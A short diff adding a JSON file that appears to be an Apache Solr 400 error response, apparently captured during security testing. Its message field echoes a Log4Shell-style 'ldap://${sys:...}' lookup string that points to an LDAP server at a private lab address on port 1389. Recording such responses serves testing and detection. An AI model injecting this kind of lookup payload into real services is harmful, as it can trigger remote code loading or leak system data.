@@ -1,0 +1,10 @@
+{
+  "responseHeader":{
+    "status":400,
+    "QTime":0},
+  "error":{
+    "metadata":[
+      "error-class","org.apache.solr.common.SolrException",
+      "root-error-class","org.apache.solr.common.SolrException"],
+    "msg":"Unsupported operation: ldap://${sys:java.version.192.168.56.103:1389/x}",
+    "code":400}}
